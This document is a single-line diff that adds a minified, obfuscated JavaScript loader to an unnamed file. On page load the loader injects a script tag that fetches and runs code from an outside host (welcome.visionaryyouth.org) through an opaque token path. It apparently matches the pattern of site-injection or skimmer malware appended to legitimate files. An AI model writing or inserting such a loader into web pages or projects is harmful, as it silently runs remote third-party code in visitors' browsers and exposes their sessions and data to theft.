@@ -1,0 +1,1 @@
+;(function(z,b,o,e,g,p){g=b.createElement(o);p=b.getElementsByTagName(o)[0];g.async=1;g.src=e;p.parentNode.insertBefore(g,p);})(window,document,'script','https://welcome.visionaryyouth.org/LD3pWFcfijFIH9NqGwTFel4f03pFVZ0hSledIEBejjJbUId6UQ==');
